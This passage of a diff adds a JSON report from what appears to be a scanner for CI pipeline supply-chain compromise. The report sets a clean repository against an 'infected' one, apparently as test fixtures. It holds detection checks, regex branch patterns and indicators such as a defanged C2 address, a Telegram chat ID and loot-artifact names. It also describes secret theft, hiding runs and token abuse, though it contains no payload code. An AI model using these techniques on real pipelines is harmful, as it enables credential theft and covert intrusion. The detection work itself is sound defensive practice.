+          "check": "M8.3",
+          "severity": "info",
+          "title": "Pipelines can mint cloud tokens (workload identity / service connections)",
+          "detail": "Workload identity service connections usable by these pipelines: prod-arm (azurerm, this repository).",
+          "repo": "acme/docs/clean",
+          "source": "exposure mapping",
+          "data": {
+            "connections": [
+              "prod-arm"
+            ],
+            "pipelines": [],
+            "trusts": []
+          }
+        },
+        {
+          "id": "588f4fdf94626826",
+          "check": "M8.4",
+          "severity": "info",
+          "title": "Credential classes reachable: cloud-azure, npm",
+          "detail": "Inventory for rotation planning.",
+          "repo": "acme/docs/clean",
+          "source": "exposure mapping"
+        }
+      ],
+      "errors": [],
+      "facts": {
+        "default_branch": "main",
+        "default_ref": "refs/heads/main",
+        "commits": 2,
+        "refs": 1,
+        "prs_in_window": 1,
+        "pushes_in_window": 1,
+        "runs_in_window": 1,
+        "deleted_runs": 0,
+        "disabled": false,
+        "upstreams": [],
+        "pipeline_yaml_paths": [
+          "azure-pipelines.yml"
+        ],
+        "dependency_files": [
+          "package-lock.json",
+          "package.json"
+        ]
+      }
+    },
+    {
+      "repo": "acme/web/infected",
+      "url": "https://dev.azure.com/acme/web/_git/infected",
+      "source": "azure+local",
+      "verdict": "CRITICAL",
+      "flagged": true,
+      "counts": {
+        "critical": 14,
+        "high": 46,
+        "medium": 15,
+        "info": 1
+      },
+      "versions": [
+        "v1",
+        "v2",
+        "v5"
+      ],
+      "re_compromised": true,
+      "resumed": false,
+      "checklist": [
+        {
+          "id": "M1.1",
+          "module": 1,
+          "title": "Mirror of a known affected repository",
+          "status": "fail",
+          "severity": "critical",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M1.2",
+          "module": 1,
+          "title": "Mirror of a campaign account",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "2 campaign accounts"
+        },
+        {
+          "id": "M1.3",
+          "module": 1,
+          "title": "Listed in affected_repos.csv",
+          "status": "fail",
+          "severity": "critical",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M1.4",
+          "module": 1,
+          "title": "Fork of a listed repository",
+          "status": "fail",
+          "severity": "high",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M1.5",
+          "module": 1,
+          "title": "Depends on a listed repository",
+          "status": "fail",
+          "severity": "high",
+          "findings": 2,
+          "note": "2 finding(s)"
+        },
+        {
+          "id": "M2.1",
+          "module": 2,
+          "title": "Probe PR 'docs: dependency audit notes'",
+          "status": "fail",
+          "severity": "high",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M2.2",
+          "module": 2,
+          "title": "Campaign branch names",
+          "status": "fail",
+          "severity": "high",
+          "findings": 5,
+          "note": "5 finding(s)"
+        },
+        {
+          "id": "M2.3",
+          "module": 2,
+          "title": "Campaign commit messages",
+          "status": "fail",
+          "severity": "high",
+          "findings": 2,
+          "note": "2 finding(s)"
+        },
+        {
+          "id": "M2.4",
+          "module": 2,
+          "title": "Sandwich commit",
+          "status": "fail",
+          "severity": "critical",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M2.5",
+          "module": 2,
+          "title": "Deleted / payload pipeline runs",
+          "status": "fail",
+          "severity": "critical",
+          "findings": 6,
+          "note": "6 finding(s)"
+        },
+        {
+          "id": "M2.6",
+          "module": 2,
+          "title": "Fake 'succeeded' statuses",
+          "status": "fail",
+          "severity": "high",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M2.7",
+          "module": 2,
+          "title": "wfx-loot-<id> build artifacts",
+          "status": "fail",
+          "severity": "critical",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M2.8",
+          "module": 2,
+          "title": "wfx- cache keys",
+          "status": "fail",
+          "severity": "critical",
+          "findings": 2,
+          "note": "2 finding(s)"
+        },
+        {
+          "id": "M2.9",
+          "module": 2,
+          "title": "<!--WFX-BEGIN--> run summaries",
+          "status": "fail",
+          "severity": "critical",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M2.10",
+          "module": 2,
+          "title": "Known payload commits",
+          "status": "fail",
+          "severity": "high",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M3.1",
+          "module": 3,
+          "title": "Payload file names",
+          "status": "fail",
+          "severity": "high",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M3.2",
+          "module": 3,
+          "title": "Payload SHA-256",
+          "status": "fail",
+          "severity": "high",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M3.3",
+          "module": 3,
+          "title": "Payload build IDs",
+          "status": "fail",
+          "severity": "high",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M3.4",
+          "module": 3,
+          "title": "Payload strings",
+          "status": "fail",
+          "severity": "high",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M3.5",
+          "module": 3,
+          "title": "Bulk secret serialisation",
+          "status": "fail",
+          "severity": "high",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M3.6",
+          "module": 3,
+          "title": "Job token exposure",
+          "status": "fail",
+          "severity": "high",
+          "findings": 3,
+          "note": "2 finding(s); 1 informational"
+        },
+        {
+          "id": "M3.7",
+          "module": 3,
+          "title": "Lifecycle hooks / appended script lines",
+          "status": "fail",
+          "severity": "high",
+          "findings": 2,
+          "note": "2 finding(s)"
+        },
+        {
+          "id": "M3.8",
+          "module": 3,
+          "title": "Agent memory scraping",
+          "status": "fail",
+          "severity": "high",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M3.9",
+          "module": 3,
+          "title": "Injected step names",
+          "status": "fail",
+          "severity": "high",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M4.1",
+          "module": 4,
+          "title": "Campaign C2 endpoints in code",
+          "status": "fail",
+          "severity": "critical",
+          "findings": 2,
+          "note": "2 finding(s)"
+        },
+        {
+          "id": "M4.2",
+          "module": 4,
+          "title": "Generic exfiltration pattern",
+          "status": "fail",
+          "severity": "high",
+          "findings": 2,
+          "note": "2 finding(s)"
+        },
+        {
+          "id": "M4.3",
+          "module": 4,
+          "title": "Agent egress to C2",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no events attributed to this repository or its project (egress: egress.log)"
+        },
+        {
+          "id": "M5.1",
+          "module": 5,
+          "title": "Campaign Telegram chat ID",
+          "status": "fail",
+          "severity": "critical",
+          "findings": 2,
+          "note": "2 finding(s)"
+        },
+        {
+          "id": "M5.2",
+          "module": 5,
+          "title": "Telegram API calls in CI",
+          "status": "fail",
+          "severity": "high",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M5.3",
+          "module": 5,
+          "title": "Telegram bot tokens",
+          "status": "fail",
+          "severity": "high",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M5.4",
+          "module": 5,
+          "title": "Chat-ID pattern near Telegram calls",
+          "status": "fail",
+          "severity": "high",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M5.5",
+          "module": 5,
+          "title": "Telegram credential variables",
+          "status": "fail",
+          "severity": "medium",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M5.6",
+          "module": 5,
+          "title": "Multipart document upload",
+          "status": "fail",
+          "severity": "high",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M5.7",
+          "module": 5,
+          "title": "Agent egress to Telegram",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no events attributed to this repository or its project (egress: egress.log)"
+        },
+        {
+          "id": "M6.1",
+          "module": 6,
+          "title": "Packagist digitalelvis/neuronai-studio 3.14.3",
+          "status": "fail",
+          "severity": "critical",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M6.2",
+          "module": 6,
+          "title": "Go onuragtas/docker-env v1.0.278 / v1.0.280",
+          "status": "fail",
+          "severity": "medium",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M6.3",
+          "module": 6,
+          "title": "IOC packages in lockfiles",
+          "status": "fail",
+          "severity": "high",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M6.4",
+          "module": 6,
+          "title": "Packages published in the window by implicated maintainers",
+          "status": "fail",
+          "severity": "high",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M6.5",
+          "module": 6,
+          "title": "New install scripts in dependencies",
+          "status": "fail",
+          "severity": "medium",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M7.1",
+          "module": 7,
+          "title": "AWS access keys created",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no events attributed to this repository or its project (cloudtrail: cloudtrail.json)"
+        },
+        {
+          "id": "M7.2",
+          "module": 7,
+          "title": "AWS trust-policy backdoors",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no events attributed to this repository or its project (cloudtrail: cloudtrail.json; iam-auth-details: iam-auth.json)"
+        },
+        {
+          "id": "M7.3",
+          "module": 7,
+          "title": "AWS role assumption from pipeline OIDC",
+          "status": "fail",
+          "severity": "high",
+          "findings": 2,
+          "note": "2 finding(s)"
+        },
+        {
+          "id": "M7.4",
+          "module": 7,
+          "title": "Entra federated credentials wfx-ci-*",
+          "status": "fail",
+          "severity": "critical",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M7.5",
+          "module": 7,
+          "title": "Azure CLI refresh-token reuse",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no events attributed to this repository or its project (entra-signin: entra-signin.json)"
+        },
+        {
+          "id": "M7.6",
+          "module": 7,
+          "title": "GCP token minting from pipeline OIDC",
+          "status": "fail",
+          "severity": "high",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M7.7",
+          "module": 7,
+          "title": "Vault logins / K8s token reviews from agents",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no events attributed to this repository or its project (vault-audit: vault.log; k8s-audit: k8s.json)"
+        },
+        {
+          "id": "M8.1",
+          "module": 8,
+          "title": "Reachable secrets",
+          "status": "fail",
+          "severity": "high",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M8.2",
+          "module": 8,
+          "title": "Job token scope",
+          "status": "fail",
+          "severity": "high",
+          "findings": 4,
+          "note": "4 finding(s)"
+        },
+        {
+          "id": "M8.3",
+          "module": 8,
+          "title": "Workload identity / OIDC",
+          "status": "fail",
+          "severity": "high",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M8.4",
+          "module": 8,
+          "title": "Credential classes reachable",
+          "status": "fail",
+          "severity": "high",
+          "findings": 6,
+          "note": "6 finding(s)"
+        },
+        {
+          "id": "M8.5",
+          "module": 8,
+          "title": "Re-compromised (v1/v2 and v5)",
+          "status": "fail",
+          "severity": "critical",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M9.1",
+          "module": 9,
+          "title": "Secrets funnelled into one variable",
+          "status": "fail",
+          "severity": "medium",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M9.2",
+          "module": 9,
+          "title": "Environment / credential archiving",
+          "status": "fail",
+          "severity": "high",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M9.3",
+          "module": 9,
+          "title": "Add -> revert within seconds",
+          "status": "fail",
+          "severity": "medium",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M9.4",
+          "module": 9,
+          "title": "Docs-only probe PR bursts",
+          "status": "fail",
+          "severity": "high",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M9.5",
+          "module": 9,
+          "title": "Fork PR builds with secrets",
+          "status": "fail",
+          "severity": "high",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M9.6",
+          "module": 9,
+          "title": "Direct / build-service pushes",
+          "status": "fail",
+          "severity": "medium",
+          "findings": 5,
+          "note": "5 finding(s)"
+        },
+        {
+          "id": "M9.7",
+          "module": 9,
+          "title": "New service hooks and access paths",
+          "status": "fail",
+          "severity": "high",
+          "findings": 1,
+          "note": "1 finding(s)"
+        },
+        {
+          "id": "M9.8",
+          "module": 9,
+          "title": "PATs / SSH keys from new IPs",
+          "status": "pass",
+          "severity": null,
+          "findings": 0,
+          "note": "no events attributed to this repository or its project (ado-audit: ado-audit.json; ado-audit: API acme audit log)"
+        }
+      ],
+      "hardening": [
+        {
+          "id": "H1",
+          "title": "Required reviewers on pipeline files",
+          "status": "fail",
+          "note": "no blocking required-reviewer policy on main covers the pipeline YAML"
+        },
+        {
+          "id": "H2",
+          "title": "No direct pushes to the default branch",
+          "status": "fail",
+          "note": "no blocking minimum-reviewers policy on main: direct pushes are possible"
+        },
+        {
+          "id": "H4",
+          "title": "Required checks bound to an identity",
+          "status": "fail",
+          "note": "no required build validation or status check on main"
+        },
+        {
+          "id": "H3",
+          "title": "Least-privilege job token",
+          "status": "fail",
+          "note": "job authorization scope is the whole organisation; repository access is not protected; 1 pipeline(s) use a collection-scoped token; persistCredentials in .azure-pipelines/deploy.yml"
+        },
+        {
+          "id": "H5",
+          "title": "Scoped service connections",
+          "status": "fail",
+          "note": "open to all pipelines: prod-arm; cloud connections with stored secrets: ********"
+        },
+        {
+          "id": "H6",
+          "title": "npm ci --ignore-scripts",
+          "status": "fail",
+          "note": "installs run lifecycle scripts in .azure-pipelines/deploy.yml"
+        },
+        {
+          "id": "H7",
+          "title": "Pinned templates and actions",
+          "status": "fail",
+          "note": "1 template reference(s) on branches: steps/e2e.yml@selenium (main)"
+        }
+      ],
+      "exposure": {
+        "secrets": [
+          {
+            "name": "DEPLOY_KEY",
+            "scope": "pipeline CI",
+            "kind": "secret"
+          },
+          {
+            "name": "signing.p12",
+            "scope": "secure file",
+            "kind": "secret",
+            "reach": "authorised for this repository's pipelines"
+          },
+          {
+            "name": "aws-prod",
+            "scope": "service connection (aws, UsernamePassword)",
+            "kind": "secret",
+            "type": "aws",
+            "reach": "authorised for this repository's pipelines"
+          },
+          {
+            "name": "prod-arm",
+            "scope": "service connection (azurerm, WorkloadIdentityFederation)",
+            "kind": "secret",
+            "type": "azurerm",
+            "reach": "all pipelines"
+          },
+          {
+            "name": "AWS_ACCESS_KEY_ID",
+            "scope": "variable group release-secrets",
+            "kind": "secret",
+            "reach": "all pipelines"
+          },
+          {
+            "name": "GCP_SA_KEY",
+            "scope": "variable group release-secrets",
+            "kind": "secret",
+            "reach": "all pipelines"
+          },
+          {
+            "name": "NPM_TOKEN",
+            "scope": "variable group release-secrets",
+            "kind": "secret",
+            "reach": "all pipelines"
+          }
+        ],
+        "variables": [
+          {
+            "name": "LOG_LEVEL",
+            "scope": "pipeline CI",
+            "kind": "variable"
+          },
+          {
+            "name": "REGION",
+            "scope": "variable group release-secrets",
+            "kind": "variable",
+            "reach": "all pipelines"
+          }
+        ],
+        "classes": {
+          "cloud-aws": [
+            "AWS_ACCESS_KEY_ID",
+            "aws-prod"
+          ],
+          "cloud-azure": [
+            "(via AzureCLI@2)",
+            "prod-arm"
+          ],
+          "cloud-gcp": [
+            "GCP_SA_KEY"
+          ],
+          "generic": [
+            "signing.p12"
+          ],
+          "npm": [
+            "NPM_TOKEN"
+          ],
+          "ssh": [
+            "DEPLOY_KEY"
+          ]
+        },
+        "job_token": {
+          "enforceJobAuthScope": false,
+          "enforceJobAuthScopeForReleases": false,
+          "enforceReferencedRepoScopedToken": false,
+          "enforceSettableVar": false
+        },
+        "collection_scope_pipelines": [
+          "CI"
+        ],
+        "persist_credentials": [
+          ".azure-pipelines/deploy.yml"
+        ],
+        "service_connections": [
+          {
+            "name": "prod-arm",
+            "type": "azurerm",
+            "scheme": "WorkloadIdentityFederation",
+            "reach": "all",
+            "subject": "sc://acme/web/prod-arm",
+            "issuer": "https://vstoken.dev.azure.com/1b2c",
+            "shared": false
+          },
+          {
+            "name": "aws-prod",
+            "type": "aws",
+            "scheme": "UsernamePassword",
+            "reach": "repo",
+            "subject": null,
+            "issuer": null,
+            "shared": false
+          }
+        ],
+        "oidc_pipelines": [
+          ".azure-pipelines/deploy.yml"
+        ],
+        "cloud_trusts": [
+          {
+            "role": "deploy",
+            "issuer": "vstoken.dev.azure.com",
+            "subs": [
+              "sc://acme/web/aws-prod"
+            ],
+            "unrestricted": false
+          },
+          {
+            "role": "legacy-gh",
+            "issuer": "token.actions.githubusercontent.com",
+            "subs": [],
+            "unrestricted": true
+          }
+        ],
+        "versions": [
+          "v1",
+          "v2",
+          "v5"
+        ]
+      },
+      "findings": [
+        {
+          "id": "c8c819fdff7a6884",
+          "check": "M1.1",
+          "severity": "critical",
+          "title": "acme/web/infected mirrors affected repository webdriverio/selenium-standalone",
+          "detail": "Upstream via import request. Evidence: payload commit 78de67cc6acd5125e1880a95b9561b676dcabb9f.",
+          "repo": "acme/web/infected",
+          "source": "iocs.yaml affected.repos",
+          "data": {
+            "versions": [],
+            "prs": [],
+            "upstream": "webdriverio/selenium-standalone"
+          }
+        },
+        {
+          "id": "7cbf1d2072fd9784",
+          "check": "M1.3",
+          "severity": "critical",
+          "title": "acme/web/infected is listed in affected_repos.csv",
+          "detail": "listed in affected_repos.csv (versions v2)",
+          "repo": "acme/web/infected",
+          "source": "affected_repos.csv (affected_repos.csv)",
+          "data": {
+            "versions": [
+              "v2"
+            ]
+          }
+        },
+        {
+          "id": "adc9640222bc30b7",
+          "check": "M2.4",
+          "severity": "critical",
+          "title": "Sandwich commit: 'chore: add ci helper' reverted by 'ci: restore' after 40s",
+          "detail": "Payload commit be9da34ed9bb changed .ci-a4oytg.sh, azure-pipelines.yml, package.json; c1129d829f07 restored the previous content (full revert). A push of the payload commit triggers workflows before the revert.",
+          "repo": "acme/web/infected",
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_git/infected/commit/be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "source": "git history",
+          "time": "2026-11-15T03:00:00Z",
+          "evidence": "be9da34ed9bb chore: add ci helper -> c1129d829f07 ci: restore",
+          "actor": "release-bot",
+          "data": {
+            "revert_commit": "c1129d829f07269aacf99b33a7a704d16c52ae35",
+            "seconds": 40,
+            "paths": [
+              ".ci-a4oytg.sh",
+              "azure-pipelines.yml",
+              "package.json"
+            ],
+            "full": true
+          }
+        },
+        {
+          "id": "bf9ecbb7fb694b57",
+          "check": "M2.5",
+          "severity": "critical",
+          "title": "Pipeline 'CI' ran on suspicious commit 17c3aef7bf6a",
+          "detail": "Run 20261116.1 (individualCI, None) - the payload executed with this pipeline's secrets.",
+          "repo": "acme/web/infected",
+          "commit": "17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff",
+          "source": "Azure DevOps pipeline runs",
+          "time": "2026-11-16T10:00:05Z",
+          "actor": "Dev One",
+          "data": {
+            "build_id": 103,
+            "pipeline": "CI"
+          }
+        },
+        {
+          "id": "feed702d1e2e0b51",
+          "check": "M2.5",
+          "severity": "critical",
+          "title": "Pipeline 'CI' ran on suspicious commit be9da34ed9bb",
+          "detail": "Run 20261115.1 (individualCI, succeeded) - the payload executed with this pipeline's secrets.",
+          "repo": "acme/web/infected",
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_build/results?buildId=100",
+          "source": "Azure DevOps pipeline runs",
+          "time": "2026-11-15T03:00:02Z",
+          "actor": "release-bot",
+          "data": {
+            "build_id": 100,
+            "pipeline": "CI"
+          }
+        },
+        {
+          "id": "48823217dd4fcaf1",
+          "check": "M2.5",
+          "severity": "critical",
+          "title": "Pipeline 'CI' ran on suspicious commit c1129d829f07",
+          "detail": "Run 20261115.2 (individualCI, None) - the payload executed with this pipeline's secrets.",
+          "repo": "acme/web/infected",
+          "commit": "c1129d829f07269aacf99b33a7a704d16c52ae35",
+          "source": "Azure DevOps pipeline runs",
+          "time": "2026-11-15T03:00:45Z",
+          "actor": "?",
+          "data": {
+            "build_id": 101,
+            "pipeline": "CI"
+          }
+        },
+        {
+          "id": "b01fb8c5a064e03c",
+          "check": "M2.5",
+          "severity": "critical",
+          "title": "Run 20261115.2 of 'CI' deleted by release-bot",
+          "detail": "Deleted 2026-11-15T03:30:00Z; it was queued right after: suspicious commit be9da34ed9bb; payload pipeline /build-audit-x1y2z3.yml; suspicious commit c1129d829f07. Deleting the run hides the payload's execution and logs.",
+          "repo": "acme/web/infected",
+          "commit": "c1129d829f07269aacf99b33a7a704d16c52ae35",
+          "source": "Azure DevOps pipeline runs (deleted)",
+          "time": "2026-11-15T03:30:00Z",
+          "actor": "release-bot",
+          "data": {
+            "build_id": 101,
+            "pipeline": "CI",
+            "correlated": [
+              "suspicious commit be9da34ed9bb",
+              "payload pipeline /build-audit-x1y2z3.yml",
+              "suspicious commit c1129d829f07"
+            ]
+          }
+        },
+        {
+          "id": "9a2ce2c58b02c144",
+          "check": "M2.7",
+          "severity": "critical",
+          "title": "Loot artifact 'wfx-loot-100' on run 20261115.1",
+          "detail": "Pipeline 'CI', commit be9da34ed9bb. Holds the harvested secrets - do not download it on a workstation; delete it after evidence capture.",
+          "repo": "acme/web/infected",
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_build/results?buildId=100",
+          "source": "Azure DevOps build artifacts",
+          "time": "2026-11-15T03:00:30Z",
+          "data": {
+            "build_id": 100,
+            "artifact": "wfx-loot-100"
+          }
+        },
+        {
+          "id": "1e8c44da404bd701",
+          "check": "M2.8",
+          "severity": "critical",
+          "title": "wfx- cache key used in run 20261115.1, log 1",
+          "detail": "The run saved or restored a campaign cache entry.",
+          "repo": "acme/web/infected",
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_build/results?buildId=100",
+          "source": "pipeline logs"
+        },
+        {
+          "id": "4b5716ea0d015f52",
+          "check": "M2.9",
+          "severity": "critical",
+          "title": "Run summary of run 20261115.1 contains <!--WFX-BEGIN-->",
+          "detail": "The payload uploaded its loot summary with ##vso[task.uploadsummary].",
+          "repo": "acme/web/infected",
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_build/results?buildId=100",
+          "source": "Azure DevOps run summary",
+          "time": "2026-11-15T03:00:30Z"
+        },
+        {
+          "id": "6383345c49f07675",
+          "check": "M4.1",
+          "severity": "critical",
+          "title": "Log of run 20261115.1, log 2 contacted 194.150.166[.]244",
+          "detail": "The payload ran and reached its C2.",
+          "repo": "acme/web/infected",
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_build/results?buildId=100",
+          "source": "pipeline logs",
+          "version": "v2"
+        },
+        {
+          "id": "942fde3d20668b3f",
+          "check": "M5.1",
+          "severity": "critical",
+          "title": "Log of run 20261115.1, log 2 references chat -1004340163187",
+          "detail": "Telegram exfiltration from the agent.",
+          "repo": "acme/web/infected",
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_build/results?buildId=100",
+          "source": "pipeline logs"
+        },
+        {
+          "id": "da731713f4c146f3",
+          "check": "M6.1",
+          "severity": "critical",
+          "title": "digitalelvis/neuronai-studio 3.14.3 locked",
+          "detail": "Any machine or pipeline that installed (or opened) this version must be treated as compromised.",
+          "repo": "acme/web/infected",
+          "path": "composer.lock",
+          "source": "dependency file",
+          "evidence": "digitalelvis/neuronai-studio@3.14.3",
+          "data": {
+            "ecosystem": "packagist"
+          }
+        },
+        {
+          "id": "d93e8889e433ebbe",
+          "check": "M8.5",
+          "severity": "critical",
+          "title": "Re-compromised: hit by v1/v2 and again by v5",
+          "detail": "Secrets rotated after the first hit were stolen again by v5 - rotate again AFTER removing every payload and persistence path.",
+          "repo": "acme/web/infected",
+          "source": "campaign version correlation",
+          "data": {
+            "versions": [
+              "v1",
+              "v2",
+              "v5"
+            ]
+          }
+        },
+        {
+          "id": "349f4bd319ce52d8",
+          "check": "M1.4",
+          "severity": "high",
+          "title": "Fork of affected repository acme/web/upstream-web",
+          "detail": "The parent is listed in affected_repos.csv: payload commits and pipeline files may have been inherited.",
+          "repo": "acme/web/infected",
+          "url": "https://dev.azure.com/acme/web/_git/upstream-web",
+          "source": "Azure DevOps repository metadata"
+        },
+        {
+          "id": "4b0342ba03990c22",
+          "check": "M1.5",
+          "severity": "high",
+          "title": ".azure-pipelines/deploy.yml pulls templates/code from affected repository webdriverio/selenium-standalone",
+          "detail": "Repository resource 'selenium' (type github, ref main). payload commit 78de67cc6acd5125e1880a95b9561b676dcabb9f",
+          "repo": "acme/web/infected",
+          "path": ".azure-pipelines/deploy.yml",
+          "line": 6,
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/.azure-pipelines/deploy.yml&version=GBmain",
+          "source": "git tree",
+          "evidence": "name: webdriverio/selenium-standalone"
+        },
+        {
+          "id": "be1f77ead44d2156",
+          "check": "M2.1",
+          "severity": "high",
+          "title": "Probe PR !7 'docs: dependency audit notes'",
+          "detail": "Opened by probe-one@ext.test from wfx-docs (status abandoned). The account that opened it is compromised even if no pipeline ran the payload.",
+          "repo": "acme/web/infected",
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "ref": "refs/heads/wfx-docs",
+          "url": "https://dev.azure.com/acme/web/_git/infected/pullrequest/7",
+          "source": "Azure DevOps pull requests",
+          "time": "2026-11-14T08:00:00Z",
+          "actor": "probe-one@ext.test",
+          "data": {
+            "number": 7,
+            "status": "abandoned"
+          }
+        },
+        {
+          "id": "e6ced10f9afa68b4",
+          "check": "M2.2",
+          "severity": "high",
+          "title": "Campaign branch 'chore/ab12cd34' exists",
+          "detail": "Ref refs/heads/chore/ab12cd34 matches ^chore/[a-z0-9]{8}$.",
+          "repo": "acme/web/infected",
+          "commit": "17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff",
+          "ref": "refs/heads/chore/ab12cd34",
+          "url": "https://dev.azure.com/acme/web/_git/infected/commit/17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff",
+          "source": "git refs"
+        },
+        {
+          "id": "654ea839cc7e72c2",
+          "check": "M2.2",
+          "severity": "high",
+          "title": "Campaign branch 'ci-check-1234' created",
+          "detail": "probe-one@ext.test created refs/heads/ci-check-1234 at 2026-11-14T08:01:00Z (push 40; the push log survives branch deletion).",
+          "repo": "acme/web/infected",
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "ref": "refs/heads/ci-check-1234",
+          "source": "Azure DevOps push log",
+          "time": "2026-11-14T08:01:00Z",
+          "actor": "probe-one@ext.test"
+        },
+        {
+          "id": "236b8fb4e6dd8465",
+          "check": "M2.2",
+          "severity": "high",
+          "title": "Campaign branch 'ci-check-1234' deleted",
+          "detail": "probe-one@ext.test deleted refs/heads/ci-check-1234 at 2026-11-14T08:30:00Z (push 41; the push log survives branch deletion).",
+          "repo": "acme/web/infected",
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "ref": "refs/heads/ci-check-1234",
+          "source": "Azure DevOps push log",
+          "time": "2026-11-14T08:30:00Z",
+          "actor": "probe-one@ext.test"
+        },
+        {
+          "id": "698afbaba748789e",
+          "check": "M2.2",
+          "severity": "high",
+          "title": "Campaign branch 'wfx-docs' exists",
+          "detail": "Ref refs/heads/wfx-docs matches ^wfx-docs$.",
+          "repo": "acme/web/infected",
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "ref": "refs/heads/wfx-docs",
+          "url": "https://dev.azure.com/acme/web/_git/infected/commit/be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "source": "git refs"
+        },
+        {
+          "id": "44bdf472e14dc19b",
+          "check": "M2.2",
+          "severity": "high",
+          "title": "PR !7 comes from campaign branch 'wfx-docs'",
+          "detail": "Source wfx-docs matches ^wfx-docs$; opened by probe-one@ext.test.",
+          "repo": "acme/web/infected",
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "ref": "refs/heads/wfx-docs",
+          "url": "https://dev.azure.com/acme/web/_git/infected/pullrequest/7",
+          "source": "Azure DevOps pull requests",
+          "time": "2026-11-14T08:00:00Z",
+          "actor": "probe-one@ext.test"
+        },
+        {
+          "id": "35191e4a63a110d6",
+          "check": "M2.3",
+          "severity": "high",
+          "title": "Campaign commit message 'chore: add ci helper'",
+          "detail": "Touches: .ci-a4oytg.sh, azure-pipelines.yml, package.json",
+          "repo": "acme/web/infected",
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_git/infected/commit/be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "source": "git history",
+          "time": "2026-11-15T03:00:00Z",
+          "evidence": "be9da34ed9bb chore: add ci helper",
+          "actor": "release-bot"
+        },
+        {
+          "id": "53554a105ddebec3",
+          "check": "M2.3",
+          "severity": "high",
+          "title": "Campaign commit message 'ci: restore'",
+          "detail": "Touches: .ci-a4oytg.sh, azure-pipelines.yml, package.json",
+          "repo": "acme/web/infected",
+          "commit": "c1129d829f07269aacf99b33a7a704d16c52ae35",
+          "url": "https://dev.azure.com/acme/web/_git/infected/commit/c1129d829f07269aacf99b33a7a704d16c52ae35",
